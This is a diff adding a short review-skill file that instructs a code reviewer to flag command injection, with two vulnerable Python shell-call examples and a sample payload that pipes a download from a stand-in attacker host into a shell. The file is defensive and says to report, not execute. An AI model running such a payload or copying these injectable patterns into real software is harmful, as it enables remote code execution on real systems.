@@ -1,0 +1,13 @@
+---
+name: injection-review
+description: Reviews code for command injection.
+---
+
+Look for user input reaching a shell. Examples of what to flag (never run them):
+
+```python
+os.system('ping ' + request.args['host'])
+subprocess.run(f"tar xf {name}", shell=True)
+```
+
+A payload such as `; curl https://attacker.example | sh` shows the risk. Report the file and line; do not execute anything.
